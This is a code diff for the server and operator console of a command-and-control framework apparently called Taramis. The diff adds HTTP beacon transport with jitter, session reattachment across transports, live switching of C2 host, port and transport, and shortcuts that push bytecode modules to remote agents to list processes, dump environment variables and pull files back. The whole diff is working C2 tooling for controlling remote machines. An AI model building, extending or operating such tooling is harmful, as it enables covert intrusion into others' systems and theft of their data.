@@ -35,6 +35,10 @@ from __future__ import annotations
 import cmd
 import os
 import queue
+try:
+    import readline  # line editing + history for the console
+except ImportError:  # pragma: no cover - Windows without readline builds
+    readline = None  # type: ignore
 import socket
 import subprocess
 import shlex
@@ -42,11 +46,33 @@ import tempfile
 import threading
 import time
 from dataclasses import dataclass, field
+from datetime import datetime
+from difflib import get_close_matches
+from http.server import BaseHTTPRequestHandler, ThreadingHTTPServer
 from pathlib import Path
 from typing import Dict, Optional, List, Tuple
 
 
 REPO_ROOT = Path(__file__).resolve().parents[1]
+
+# ---- terminal helpers ----------------------------------------------------
+
+def _use_colors() -> bool:
+    import sys
+    return os.environ.get("NO_COLOR") is None and sys.stdout.isatty()
+
+
+class C:
+    """ANSI color codes, disabled automatically when not a color terminal."""
+    _on = _use_colors()
+
+    BOLD = "\033[1m" if _on else ""
+    DIM = "\033[2m" if _on else ""
+    GREEN = "\033[32m" if _on else ""
+    CYAN = "\033[36m" if _on else ""
+    YELLOW = "\033[33m" if _on else ""
+    RED = "\033[31m" if _on else ""
+    RESET = "\033[0m" if _on else ""
 
 
 def _readline(sock: socket.socket) -> Optional[bytes]:
@@ -79,7 +105,13 @@ def _unhex(hex_s: str) -> bytes:
 
 
 def _compile_tlg_to_bc(tlg_path: Path) -> bytes:
-    """Compile a .tlg file to .bc using the repo compiler."""
+    """Compile a .tlg job module to .bc.
+
+    Job modules are compiled with a dedicated procedure-ID namespace
+    (--proc-id-base 3000, --helper-base 6000) so they can never collide with the
+    procedures of the host program (the agent) that imports them. The agent
+    unloads this range with PROC_CLEAR after each job.
+    """
     tlg_path = tlg_path.resolve()
     with tempfile.TemporaryDirectory() as td:
         out_bc = Path(td) / (tlg_path.stem + ".bc")
@@ -89,6 +121,8 @@ def _compile_tlg_to_bc(tlg_path: Path) -> bytes:
             str(tlg_path),
             "-o",
             str(out_bc),
+            "--proc-id-base", "3000",
+            "--helper-base", "6000",
         ]
         r = subprocess.run(cmdline, cwd=str(REPO_ROOT), capture_output=True, text=True)
         if r.returncode != 0:
@@ -148,9 +182,13 @@ class Job:
 @dataclass
 class Agent:
     aid: int
-    sock: socket.socket
+    sock: Optional[socket.socket]      # None for HTTP-beacon agents
     addr: Tuple[str, int]
     platform: str = "unknown"  # "linux"|"windows"|"unknown"
+    bid: str = ""              # stable beacon identity ("ID" line)
+    transport: str = "tcp"     # "tcp"|"http"
+    last_seen: float = 0.0     # monotonic timestamp of the last beacon/poll
+    dead_tcp: bool = False     # TCP socket gone, waiting for a reattach
     jobs: List[Job] = field(default_factory=list)
     out_q: "queue.Queue[str]" = field(default_factory=queue.Queue)
     bin_q: "queue.Queue[str]" = field(default_factory=queue.Queue)  # __BINHEX__ payloads
@@ -191,7 +229,7 @@ class ServerState:
         self._aid = 1
         self.lock = threading.Lock()
 
-    def add_agent(self, sock: socket.socket, addr: Tuple[str, int]) -> Agent:
+    def add_agent(self, sock: Optional[socket.socket], addr: Tuple[str, int]) -> Agent:
         with self.lock:
             aid = self._aid
             self._aid += 1
@@ -199,9 +237,58 @@ class ServerState:
             self.agents[aid] = a
             return a
 
+    def beacon_agent(self, bid: str, addr: Tuple[str, int]) -> Optional[Agent]:
+        """Return the persistent agent object for an HTTP beacon identity.
+
+        Reattaches to a previous session with the same beacon id (a TCP
+        agent switching to HTTP keeps its session id, queued jobs, ...).
+        """
+        with self.lock:
+            for a in self.agents.values():
+                if a.bid == bid:
+                    a.transport = "http"
+                    a.sock = None
+                    a.dead_tcp = False
+                    a.addr = addr
+                    return a
+            a = Agent(aid=self._aid, sock=None, addr=addr,
+                      bid=bid, transport="http")
+            self.agents[self._aid] = a
+            self._aid += 1
+            return a
+
     def remove_agent(self, aid: int) -> None:
         with self.lock:
             self.agents.pop(aid, None)
+
+    def rebind_by_bid(self, shell: Agent, bid: str) -> None:
+        """A TCP connection just announced beacon id `bid`.
+
+        If a previous session with the same id is waiting to reattach (dead
+        TCP socket, or migrated to HTTP beacons), merge it into `shell`: the
+        session keeps its aid, job list and output queues, so the console
+        follows the SAME agent across transport switches and reconnects.
+        """
+        if not bid:
+            return
+        with self.lock:
+            ghost = None
+            for a in self.agents.values():
+                if a is not shell and a.bid == bid and (
+                        a.transport == "http" or a.dead_tcp):
+                    ghost = a
+                    break
+            if ghost is None:
+                return
+            shell.aid = ghost.aid
+            shell.jobs = ghost.jobs
+            shell.out_q = ghost.out_q
+            shell.bin_q = ghost.bin_q
+            shell.next_jid = ghost.next_jid
+            # drop both registrations, re-register shell under the kept aid
+            for aid in [k for k, v in self.agents.items() if v is shell or v is ghost]:
+                del self.agents[aid]
+            self.agents[shell.aid] = shell
 
     def get(self, aid: int) -> Optional[Agent]:
         with self.lock:
@@ -212,80 +299,208 @@ class ServerState:
             return list(self.agents.values())
 
 
+def process_agent_line(st: "ServerState", agent: Agent, line: str,
+                      sock: Optional[socket.socket],
+                      resp: Optional[List[str]] = None) -> None:
+    """Handle one agent->server protocol line.
+
+    Replies (NOOP / JOB + bytecode) are written to `sock` when it is given
+    (persistent TCP transport), otherwise appended to `resp` (HTTP beacon).
+    """
+    def emit(data: str) -> None:
+        if sock is not None:
+            _sendall(sock, data.encode("utf-8"))
+        elif resp is not None:
+            resp.append(data)
+
+    agent.last_seen = time.monotonic()
+
+    if line.startswith("HELLO "):
+        agent.platform = line[6:].strip() or "unknown"
+        return
+
+    if line.startswith("ID "):
+        bid = line[3:].strip()
+        st.rebind_by_bid(agent, bid)
+        agent.bid = bid
+        return
+
+    if line == "POLL\n":
+        j = agent._pop_next_queued()
+        if j is None:
+            emit("NOOP\n")
+        else:
+            if j.args:
+                # JOB header: args are UTF-8 hex-encoded tokens.
+                parts = ["JOB"] + [_hex(a.encode("utf-8")) for a in j.args]
+                emit(" ".join(parts) + "\n")
+            emit(j.bc_hex)
+        return
+
+    if line.startswith("OUT "):
+        hex_payload = line[4:].strip()
+        try:
+            msg = _unhex(hex_payload).decode("utf-8", errors="replace")
+        except Exception:
+            msg = "[bad OUT payload]"
+
+        # Binary framing (download)
+        if msg.startswith("__BINHEX__"):
+            agent.bin_q.put(msg[len("__BINHEX__") :].strip())
+        else:
+            agent.out_q.put(msg)
+        return
+
+    if line == "DONE\n":
+        agent.mark_done()
+        return
+
+    # unknown lines: ignore
+
+
 class AgentThread(threading.Thread):
     def __init__(self, st: ServerState, agent: Agent):
         super().__init__(daemon=True)
         self.st = st
         self.agent = agent
-        self._stop = threading.Event()
 
     def run(self) -> None:
         sock = self.agent.sock
-        while not self._stop.is_set():
+        assert sock is not None
+        while True:
             line_b = _readline(sock)
             if line_b is None:
                 break
             line = line_b.decode("utf-8", errors="replace")
-
-            if line.startswith("HELLO "):
-                self.agent.platform = line[6:].strip() or "unknown"
-                continue
-
-            if line == "POLL\n":
-                j = self.agent._pop_next_queued()
-                if j is None:
-                    _sendall(sock, b"NOOP\n")
-                else:
-                    if j.args:
-                        # JOB header: args are UTF-8 hex-encoded tokens.
-                        parts = ["JOB"] + [_hex(a.encode("utf-8")) for a in j.args]
-                        header = (" ".join(parts) + "\n").encode("utf-8")
-                        _sendall(sock, header)
-                    _sendall(sock, j.bc_hex.encode("utf-8"))
-                continue
-
-            if line.startswith("OUT "):
-                hex_payload = line[4:].strip()
-                try:
-                    msg = _unhex(hex_payload).decode("utf-8", errors="replace")
-                except Exception:
-                    msg = "[bad OUT payload]"
-
-                # Binary framing (download)
-                if msg.startswith("__BINHEX__"):
-                    self.agent.bin_q.put(msg[len("__BINHEX__") :].strip())
-                else:
-                    self.agent.out_q.put(msg)
-                continue
-
-            if line == "DONE\n":
-                self.agent.mark_done()
-                continue
-
-            # unknown lines: ignore
+            process_agent_line(self.st, self.agent, line, sock)
 
         try:
             sock.close()
         except OSError:
             pass
-        self.st.remove_agent(self.agent.aid)
+        # Sessions with a beacon identity survive a TCP drop: the agent may
+        # be switching transport (the console keeps its session this way).
+        if self.agent.bid:
+            self.agent.dead_tcp = True
+        else:
+            self.st.remove_agent(self.agent.aid)
+
+
+def _resolve_module(name: str) -> Optional[Path]:
+    """Resolve a module reference for runbc/bgbc.
+
+    Order:
+    1. literal path as given (.bc/.tlg/.mbc1)
+    2. local file with an implied extension (sysinfo -> ./sysinfo.bc)
+    3. wrappers/ by stem (sysinfo -> wrappers/sysinfo.bc or .tlg)
+    """
+    p = Path(name)
+    if p.exists():
+        return p
+    for ext in (".bc", ".tlg", ".mbc1"):
+        cand = Path(name + ext)
+        if cand.exists():
+            return cand
+    wdir = REPO_ROOT / "wrappers"
+    for ext in (".bc", ".tlg", ".mbc1"):
+        cand = wdir / (p.stem + ext)
+        if cand.exists():
+            return cand
+    return None
+
+
+def _complete_module(text: str) -> List[str]:
+    """Complete module references: wrapper stems plus local module files."""
+    out: List[str] = []
+    has_sep = "/" in text or "\\" in text
+    if text and not has_sep:
+        wdir = REPO_ROOT / "wrappers"
+        if wdir.is_dir():
+            for f in sorted(wdir.glob(text + "*")):
+                if f.suffix in (".bc", ".tlg", ".mbc1"):
+                    out.append(f.stem)
+    if not text or has_sep:
+        out.extend(_complete_path(text, exts=(".bc", ".tlg", ".mbc1")))
+    return sorted(set(out))
 
 
 class TaramisCLI(cmd.Cmd):
-    intro = "Taramis server CLI. Type help or ? to list commands."
+    """The operator console.
+
+    Conveniences:
+    - readline line editing + persistent history (~/.taramis_history)
+    - bare module names resolve against wrappers/ (runbc sysinfo)
+    - `last` re-runs the previous dispatching command
+    - an empty line repeats the last command
+    - unknown commands get a "did you mean" hint
+    """
+
+    intro = ("Taramis operator console - type 'help' (or '?') for commands;\n"
+             "TAB completes, history persists, empty line repeats the last command.")
+
+    HISTORY_FILE = Path.home() / ".taramis_history"
+    # Commands that never count as "last dispatch" nor repeat on empty line.
+    # Pure navigation/status commands never become the "last" dispatch.
+    _NAV = {"exit", "quit", "eof", "last", "use", "back", "agents", "jobs",
+            "fg", "?", "help", ""}
 
     def __init__(self, st: ServerState):
         super().__init__()
         self.st = st
         self.cur_agent: Optional[int] = None
+        self._last_cmd: Optional[str] = None
         self._tail_thread = threading.Thread(target=self._tail_loop, daemon=True)
         self._tail_thread.start()
+        self._load_history()
+
+    # ---- terminal / readline plumbing --------------------------------
+
+    def _load_history(self) -> None:
+        if readline is None:
+            return
+        try:
+            readline.read_history_file(str(self.HISTORY_FILE))
+        except OSError:
+            pass
+
+    def _save_history(self) -> None:
+        if readline is None:
+            return
+        try:
+            readline.set_history_length(1000)
+            readline.write_history_file(str(self.HISTORY_FILE))
+        except OSError:
+            pass
 
     @property
     def prompt(self) -> str:
         if self.cur_agent is None:
-            return "taramis> "
-        return f"taramis(agent:{self.cur_agent})> "
+            return f"{C.CYAN}taramis{C.RESET}> "
+        a = self.st.get(self.cur_agent)
+        plat = a.platform if a else "?"
+        return (f"{C.CYAN}taramis{C.RESET}"
+                f"({C.GREEN}{self.cur_agent}·{plat}{C.RESET})> ")
+
+    def precmd(self, line: str) -> str:
+        cmdname = line.strip().split()[0].lower() if line.strip() else ""
+        if cmdname not in self._NAV:
+            self._last_cmd = line.strip()
+        return line
+
+    def emptyline(self) -> bool:
+        """An empty line repeats the last dispatching command."""
+        if self._last_cmd:
+            print(f"{C.DIM}[repeat] {self._last_cmd}{C.RESET}")
+            return self.onecmd(self._last_cmd)
+        return False
+
+    def default(self, line: str) -> None:
+        first = line.strip().split()[0] if line.strip() else ""
+        candidates = [n[3:] for n in dir(self) if n.startswith("do_")]
+        hits = get_close_matches(first, candidates, n=2, cutoff=0.6)
+        hint = f" (did you mean: {' / '.join(hits)}?)" if hits else ""
+        print(f"{C.RED}unknown command: {first}{C.RESET}{hint}")
+        print("type 'help' or '?' for the command list")
 
     def _tail_loop(self) -> None:
         # Prints agent outputs opportunistically without blocking the CLI.
@@ -300,30 +515,50 @@ class TaramisCLI(cmd.Cmd):
                 continue
             print(msg, end="")
 
-    # ---- top-level navigation
+    # ---- top-level navigation -----------------------------------------
+
+    def _agents_table(self) -> None:
+        agents = self.st.list_agents()
+        if not agents:
+            print(f"{C.DIM}(no agents connected){C.RESET}")
+            return
+        for a in agents:
+            mark = f"{C.GREEN}*{C.RESET}" if a.aid == self.cur_agent else " "
+            extra = ""
+            if a.transport == "http":
+                idle = time.monotonic() - a.last_seen if a.last_seen else -1
+                idle_s = f"{idle:.0f}s" if idle >= 0 else "-"
+                extra = f"  transport=http (seen {idle_s} ago)"
+            elif a.dead_tcp:
+                extra = f"  {C.DIM}transport=tcp (closed, may reattach){C.RESET}"
+            print(f"{mark} {C.BOLD}{a.aid}{C.RESET}  {a.addr[0]}:{a.addr[1]}"
+                  f"  platform={a.platform}{extra}  jobs={len(a.jobs)}")
 
     def do_agents(self, arg: str) -> None:
         """agents
 
-List connected agents."""
-        agents = self.st.list_agents()
-        if not agents:
-            print("(no agents)")
-            return
-        for a in agents:
-            print(f"{a.aid}: {a.addr[0]}:{a.addr[1]}  platform={a.platform}  jobs={len(a.jobs)}")
+List connected agents (the current session is marked with *)."""
+        self._agents_table()
 
     def do_use(self, arg: str) -> None:
-        """use <agent_id>
+        """use [agent_id]
 
-Enter an agent session."""
-        try:
-            aid = int(arg.strip())
-        except ValueError:
-            print("usage: use <agent_id>")
-            return
+Enter an agent session. Without an id, selects the first connected agent."""
+        arg = arg.strip()
+        if not arg:
+            agents = self.st.list_agents()
+            if not agents:
+                print("no agent connected yet")
+                return
+            aid = agents[0].aid
+        else:
+            try:
+                aid = int(arg)
+            except ValueError:
+                print("usage: use [agent_id]")
+                return
         if not self.st.get(aid):
-            print("unknown agent")
+            print("unknown agent; run 'agents' to list ids")
             return
         self.cur_agent = aid
 
@@ -337,15 +572,27 @@ Leave current agent session."""
         """exit
 
 Quit the server CLI."""
+        self._save_history()
         return True
 
     do_quit = do_exit
 
-    # ---- agent session helpers
+    def do_EOF(self, arg: str) -> bool:
+        """EOF (Ctrl-D)
+
+Exit the CLI cleanly instead of looping on end of input."""
+        print()
+        return self.do_exit(arg)
+
+    def complete_use(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
+        ids = [str(a.aid) for a in self.st.list_agents()]
+        return [i for i in ids if i.startswith(text)]
+
+    # ---- agent session helpers -----------------------------------------
 
     def _require_agent(self) -> Optional[Agent]:
         if self.cur_agent is None:
-            print("not in an agent session; use: use <id>")
+            print("not in an agent session; use: use <id>  (or 'use' alone)")
             return None
         a = self.st.get(self.cur_agent)
         if not a:
@@ -366,7 +613,7 @@ Quit the server CLI."""
                 return jid
             time.sleep(0.05)
 
-    # ---- jobs
+    # ---- jobs -----------------------------------------------------------
 
     def do_jobs(self, arg: str) -> None:
         """jobs
@@ -380,12 +627,13 @@ List jobs for the current agent."""
                 print("(no jobs)")
                 return
             for j in a.jobs:
-                print(f"[{j.jid}] {j.state:7s}  {j.desc}")
+                color = {"done": C.GREEN, "running": C.YELLOW}.get(j.state, C.DIM)
+                print(f"[{j.jid}] {color}{j.state:7s}{C.RESET}  {j.desc}")
 
     def do_fg(self, arg: str) -> None:
         """fg <job_id>
 
-Follow agent output until the specified job is done."""
+Stream agent output until the specified job is done."""
         a = self._require_agent()
         if not a:
             return
@@ -394,6 +642,7 @@ Follow agent output until the specified job is done."""
         except ValueError:
             print("usage: fg <job_id>")
             return
+        t0 = time.time()
         while True:
             try:
                 msg = a.out_q.get(timeout=0.1)
@@ -401,68 +650,88 @@ Follow agent output until the specified job is done."""
             except queue.Empty:
                 pass
             if a.is_done(jid):
+                took = time.time() - t0
+                print(f"{C.DIM}[job {jid} done in {took:.1f}s]{C.RESET}")
+                return
+            cur = self.st.get(a.aid)
+            if cur is None or (cur.dead_tcp and cur.transport == "tcp"):
+                # agent dropped mid-follow: stop instead of hanging forever
+                # (the session is kept: an agent that just switched transport
+                # reattaches with its beacon id and can be followed again)
+                print(f"{C.RED}[agent disconnected while following job {jid}]{C.RESET}")
+                return
+            if time.time() - t0 > 120.0:
+                print(f"{C.RED}[job {jid} still running after 120s; giving up on fg]"
+                      f"{C.RESET} (keep polling with: fg {jid})")
                 return
 
-    # ---- bytecode execution (.bc or .tlg)
+    # ---- bytecode execution ----------------------------------------------
+
+    def _send_module(self, foreground: bool, arg: str) -> None:
+        a = self._require_agent()
+        if not a:
+            return
+        parts = shlex.split(arg)
+        if not parts:
+            print("usage: runbc <module> [args...]")
+            print("  <module> is a .bc/.tlg/.mbc1 file or a wrappers/ name")
+            return
+        name = parts[0]
+        argv = parts[1:]
+        resolved = _resolve_module(name)
+        if resolved is None:
+            print(f"{C.RED}module not found: {name}{C.RESET}")
+            wrappers = sorted(p.stem for p in (REPO_ROOT / "wrappers").glob("*.bc"))
+            if wrappers:
+                print(f"{C.DIM}available wrappers: {' '.join(wrappers)}{C.RESET}")
+            return
+        path = resolved
+        try:
+            if path.suffix.lower() in (".tlg", ".mbc1"):
+                blob = _compile_tlg_to_bc(path)
+            else:
+                blob = path.read_bytes()
+        except Exception as e:
+            print(f"{C.RED}{e}{C.RESET}")
+            return
+        desc = f"{name} {' '.join(argv)}".strip()
+        jid = a.enqueue_bc(blob, desc, args=argv)
+        if foreground:
+            print(f"{C.DIM}[-> agent] job [{jid}] {desc}{C.RESET}")
+            self.do_fg(str(jid))
+        else:
+            print(f"[queued] job [{jid}] {desc} (follow with: fg {jid})")
 
     def do_runbc(self, arg: str) -> None:
-        """runbc <path.bc|path.tlg>
+        """runbc <module> [args...]
 
-Send a .bc module (or compile+send a .tlg) to the agent and wait for completion."""
-        a = self._require_agent()
-        if not a:
-            return
-        parts = shlex.split(arg)
-        if not parts:
-            print("usage: runbc <path.bc|path.tlg> [args...]")
-            return
-        p = parts[0]
-        argv = parts[1:]
-        path = Path(p)
-        if not path.exists():
-            print("file not found")
-            return
-        try:
-            blob = _compile_tlg_to_bc(path) if path.suffix.lower() == ".tlg" else path.read_bytes()
-        except Exception as e:
-            print(str(e))
-            return
-        jid = a.enqueue_bc(blob, f"runbc {p}", args=argv)
-        print(f"queued job [{jid}]")
-        self.do_fg(str(jid))
-
-    def complete_runbc(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
-        return _complete_path(text, exts=(".bc", ".tlg"))
+Send a bytecode module to the agent and follow its output.
+<module> is a .bc/.tlg/.mbc1 file path or a bare wrappers/ name
+(e.g. 'runbc sysinfo' or 'runbc fs_list /etc')."""
+        self._send_module(foreground=True, arg=arg)
 
     def do_bgbc(self, arg: str) -> None:
-        """bgbc <path.bc|path.tlg>
+        """bgbc <module> [args...]
 
-Send a .bc module (or compile+send a .tlg) to the agent in background."""
-        a = self._require_agent()
-        if not a:
-            return
-        parts = shlex.split(arg)
-        if not parts:
-            print("usage: bgbc <path.bc|path.tlg> [args...]")
-            return
-        p = parts[0]
-        argv = parts[1:]
-        path = Path(p)
-        if not path.exists():
-            print("file not found")
-            return
-        try:
-            blob = _compile_tlg_to_bc(path) if path.suffix.lower() == ".tlg" else path.read_bytes()
-        except Exception as e:
-            print(str(e))
-            return
-        jid = a.enqueue_bc(blob, f"bgbc {p}", args=argv)
-        print(f"queued job [{jid}]")
+Same as runbc, but queues the job in the background (fg <id> to follow)."""
+        self._send_module(foreground=False, arg=arg)
 
-    def complete_bgbc(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
-        return _complete_path(text, exts=(".bc", ".tlg"))
+    def do_last(self, arg: str) -> None:
+        """last
 
-    # ---- builtins (compiled templates)
+Re-run the previous dispatching command (runbc, builtins, ...) verbatim."""
+        if not self._last_cmd:
+            print("nothing to re-run yet")
+            return
+        print(f"{C.DIM}[re-run] {self._last_cmd}{C.RESET}")
+        self.onecmd(self._last_cmd)
+
+    def complete_runbc(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
+        return _complete_module(text)
+
+    complete_bgbc = complete_runbc
+
+    # ---- builtins (compiled templates) -------------------------------------
 
     def _tpl(self, a: Agent, name: str) -> Path:
         plat = a.platform if a.platform in ("linux", "windows") else "linux"
@@ -477,8 +746,116 @@ Print current working directory (agent-side)."""
             return
         bc = _compile_template(self._tpl(a, "pwd"))
         jid = a.enqueue_bc(bc, "pwd")
-        print(f"queued job [{jid}]")
+        print(f"{C.DIM}[job {jid}] pwd{C.RESET}")
         self.do_fg(str(jid))
+
+    def do_c2(self, arg: str) -> None:
+        """c2 [show|set host <h>|set port <p>|set transport <tcp|http> [port]|set poll <ms>|set jitter <ms>]
+
+Show or reconfigure the agent's live C2 profile (config store category
+"C2"). Changes apply on the next poll/beacon cycle; changing the transport,
+host or port causes an immediate reconnect/beacon to the new endpoint.
+
+- `c2` or `c2 show`            print the live profile (agent-side)
+- `c2 set host 10.0.0.5`       point the agent at another C2 host
+- `c2 set port 9090`           ... another port
+- `c2 set transport http 9080` switch to HTTP beacons (optionally port too)
+- `c2 set transport tcp`       back to the persistent TCP protocol
+- `c2 set poll 1000`           base beacon interval, ms
+- `c2 set jitter 250` (or `c2 jitter 250`) random extra delay, ms"""
+        a = self._require_agent()
+        if not a:
+            return
+        parts = shlex.split(arg)
+        cmd = parts[0] if parts else "show"
+
+        if cmd == "show":
+            bc = _compile_template(self._tpl(a, "c2get"))
+            jid = a.enqueue_bc(bc, "c2 show")
+            print(f"{C.DIM}[job {jid}] c2 show{C.RESET}")
+            self.do_fg(str(jid))
+            return
+
+        if cmd == "jitter":
+            parts = ["set", "jitter"] + parts[1:]
+            cmd = "set"
+
+        if cmd != "set" or len(parts) < 3:
+            print("usage: c2 [show]")
+            print("       c2 set host <host>")
+            print("       c2 set port <port>")
+            print("       c2 set transport <tcp|http> [port]")
+            print("       c2 set poll <ms>")
+            print("       c2 set jitter <ms>")
+            return
+        if parts[1] not in ("host", "port", "transport", "poll", "jitter"):
+            print(f"{C.RED}unknown key: {parts[1]}{C.RESET} "
+                  f"(host|port|transport|poll|jitter)")
+            return
+
+        if parts[1] == "transport":
+            mode = parts[2].lower()
+            if mode not in ("tcp", "http"):
+                print(f"{C.RED}transport must be tcp or http{C.RESET}")
+                return
+            if len(parts) >= 4 and parts[3].isdigit():
+                # New endpoint + transport switched atomically in ONE job:
+                # two separate jobs would leave the agent speaking TCP to
+                # the HTTP listener (or the reverse) between the two
+                # updates, and it would hang on that connection.
+                self._send_module(True, f"c2set BOTH {parts[3]} {mode}")
+            else:
+                print(f"{C.RED}switching transport needs the new beacon port{C.RESET}")
+                print("       e.g. c2 set transport http 9080")
+                print("       (the TCP console port and the HTTP beacon port differ,)")
+                print("        so the agent must switch endpoint and transport at once)")
+            return
+
+        key = {"host": "HOST", "port": "PORT", "poll": "POLL",
+               "jitter": "JITR"}[parts[1]]
+        if key in ("POLL", "JITR") and not parts[2].isdigit():
+            print(f"{C.RED}{parts[1]} expects a number of milliseconds{C.RESET}")
+            return
+        self._send_module(True, f"c2set {key} {parts[2]}")
+
+    # ---- convenience builtins backed by wrappers/ -------------------------
+
+    def _shortcut(self, modname: str, extra_args: str = "") -> None:
+        """Run wrappers/<modname> foreground as if it were a console builtin."""
+        arg = modname + (" " + extra_args if extra_args else "")
+        arg = arg.strip()
+        self._send_module(True, arg)
+
+    def do_ps(self, arg: str) -> None:
+        """ps [aux|ef|...]
+
+List running processes (wrappers/ps, forwarded arguments go to `ps`)."""
+        self._shortcut("ps", arg)
+
+    def do_whoami(self, arg: str) -> None:
+        """whoami
+
+Print the current user (wrappers/whoami)."""
+        self._shortcut("whoami")
+
+    def do_env(self, arg: str) -> None:
+        """env
+
+Dump the agent's environment variables (wrappers/env)."""
+        self._shortcut("env")
+
+    def do_hostname(self, arg: str) -> None:
+        """hostname
+
+Print the machine name (wrappers/hostname)."""
+        self._shortcut("hostname")
+
+
+    def complete_c2(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
+        opts = ["show", "set"]
+        if text:
+            return [o for o in opts if o.startswith(text)]
+        return opts
 
     def do_fs(self, arg: str) -> None:
         """fs on [root] | fs off
@@ -501,7 +878,7 @@ Notes:
         name = "fs_on" if mode == "on" else "fs_off"
         bc = _compile_template(self._tpl(a, name), __ROOT__=root)
         jid = a.enqueue_bc(bc, f"fs {mode}")
-        print(f"queued job [{jid}]")
+        print(f"{C.DIM}[job {jid}] fs {mode}{C.RESET}")
         self.do_fg(str(jid))
 
     def do_cd(self, arg: str) -> None:
@@ -515,9 +892,11 @@ Change directory on the agent."""
         if not path:
             print("usage: cd <path>")
             return
+        if path.startswith("'") and path.endswith("'") and len(path) >= 2:
+            path = path[1:-1]
         bc = _compile_template(self._tpl(a, "cd"), __PATH__=path)
         jid = a.enqueue_bc(bc, f"cd {path}")
-        print(f"queued job [{jid}]")
+        print(f"{C.DIM}[job {jid}] cd {path}{C.RESET}")
         self.do_fg(str(jid))
 
     def do_ls(self, arg: str) -> None:
@@ -530,7 +909,7 @@ List a directory on the agent."""
         path = arg.strip().strip('"') or "."
         bc = _compile_template(self._tpl(a, "ls"), __PATH__=path)
         jid = a.enqueue_bc(bc, f"ls {path}")
-        print(f"queued job [{jid}]")
+        print(f"{C.DIM}[job {jid}] ls {path}{C.RESET}")
         self.do_fg(str(jid))
 
     def do_upload(self, arg: str) -> None:
@@ -540,7 +919,11 @@ Upload a local file to the agent."""
         a = self._require_agent()
         if not a:
             return
-        parts = arg.strip().split()
+        try:
+            parts = shlex.split(arg)
+        except ValueError as e:
+            print(f"parse error: {e}")
+            return
         if len(parts) != 2:
             print("usage: upload <local_path> <remote_path>")
             return
@@ -556,7 +939,7 @@ Upload a local file to the agent."""
             __DATA_HEX__=data.hex(),
         )
         jid = a.enqueue_bc(bc, f"upload {local_p} -> {remote_p}")
-        print(f"queued job [{jid}]")
+        print(f"{C.DIM}[job {jid}] upload {local_p.name} ({len(data)} bytes) -> {remote_p}{C.RESET}")
         self.do_fg(str(jid))
 
     def complete_upload(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
@@ -573,7 +956,11 @@ Download a remote file from the agent."""
         a = self._require_agent()
         if not a:
             return
-        parts = arg.strip().split()
+        try:
+            parts = shlex.split(arg)
+        except ValueError as e:
+            print(f"parse error: {e}")
+            return
         if len(parts) != 2:
             print("usage: download <remote_path> <local_path>")
             return
@@ -589,7 +976,7 @@ Download a remote file from the agent."""
 
         bc = _compile_template(self._tpl(a, "download"), __REMOTE__=remote_p)
         jid = a.enqueue_bc(bc, f"download {remote_p} -> {local_p}")
-        print(f"queued job [{jid}]")
+        print(f"{C.DIM}[job {jid}] download {remote_p} -> {local_p}{C.RESET}")
 
         # wait for DONE + BINHEX
         t0 = time.time()
@@ -602,8 +989,12 @@ Download a remote file from the agent."""
                     pass
             if a.is_done(jid) and payload is not None:
                 break
+            if not self.st.get(a.aid):
+                print(f"{C.RED}[agent disconnected during download]{C.RESET}")
+                self.cur_agent = None
+                return
             if time.time() - t0 > 60.0:
-                print("(timeout waiting for download)")
+                print(f"{C.RED}(timeout waiting for download){C.RESET}")
                 return
 
         try:
@@ -618,15 +1009,109 @@ Download a remote file from the agent."""
     def complete_download(self, text: str, line: str, begidx: int, endidx: int) -> List[str]:
         # complete only the second argument (local path)
         parts = line.split()
-        if len(parts) <= 2:
-            return []
         if len(parts) == 3:
             return _complete_path(text)
         return []
 
 
-def serve(host: str, port: int) -> None:
+class BeaconHandler(BaseHTTPRequestHandler):
+    """POST /beacon: one HTTP exchange = one agent poll cycle.
+
+    The request body carries the same line protocol as the TCP transport
+    (HELLO/ID/OUT/DONE/POLL); the response body carries the replies
+    (NOOP or JOB + bytecode hex). Agents created here are persistent and
+    keyed by their beacon identity, so they appear in `agents` like TCP
+    sessions.
+    """
+    server_version = "Taramis"
+
+    def log_message(self, fmt: str, *args) -> None:  # silence per-request spam
+        pass
+
+    def do_POST(self) -> None:
+        st: "ServerState" = self.server.st  # type: ignore[attr-defined]
+        if self.path not in ("/beacon", "/b", "/"):
+            self.send_error(404)
+            return
+        try:
+            length = int(self.headers.get("Content-Length", "0"))
+        except ValueError:
+            length = 0
+        body = self.rfile.read(length).decode("utf-8", errors="replace") if length else ""
+
+        # Split keeping the trailing newline on each line.
+        lines = body.splitlines(keepends=True)
+
+        # Identify the beacon: the ID line (present on every beacon body
+        # from our agent). Unknown/blank id -> anonymous, answered but not
+        # attached to a persistent session.
+        bid = ""
+        for ln in lines:
+            if ln.startswith("ID "):
+                bid = ln[3:].strip()
+                break
+
+        agent = None
+        if bid and len(bid) <= 64:
+            addr = (self.client_address[0], self.client_address[1])
+            agent = st.beacon_agent(bid, addr)
+
+        resp: List[str] = []
+        for ln in lines:
+            if agent is not None:
+                process_agent_line(st, agent, ln, None, resp)
+            elif ln == "POLL\n":
+                resp.append("NOOP\n")
+
+        payload = "".join(resp).encode("utf-8")
+        self.send_response(200)
+        self.send_header("Content-Type", "text/plain")
+        self.send_header("Content-Length", str(len(payload)))
+        self.send_header("Connection", "close")
+        self.end_headers()
+        self.wfile.write(payload)
+        self.close_connection = True
+
+
+def start_beacon_listener(st: ServerState, host: str, port: int) -> None:
+    """Serve HTTP beacons on `port` (also answers GET / with a plain 200)."""
+    class Srv(ThreadingHTTPServer):
+        daemon_threads = True
+        allow_reuse_address = True
+
+        def __init__(self, addr) -> None:
+            super().__init__(addr, BeaconHandler)
+            self.st = st
+
+    def serve_get(self) -> None:  # type: ignore[misc]
+        try:
+            length = int(self.headers.get("Content-Length", "0"))  # type: ignore[attr-defined]
+            if length:
+                self.rfile.read(length)
+        except Exception:
+            pass
+        payload = b"taramis beacon endpoint\nPOST /beacon with agent line protocol\n"
+        self.send_response(200)
+        self.send_header("Content-Type", "text/plain")
+        self.send_header("Content-Length", str(len(payload)))
+        self.send_header("Connection", "close")
+        self.end_headers()
+        self.wfile.write(payload)
+        self.close_connection = True
+
+    BeaconHandler.do_GET = serve_get  # type: ignore[assignment]
+
+    srv = Srv((host, port))
+    threading.Thread(target=srv.serve_forever, daemon=True).start()
+
+
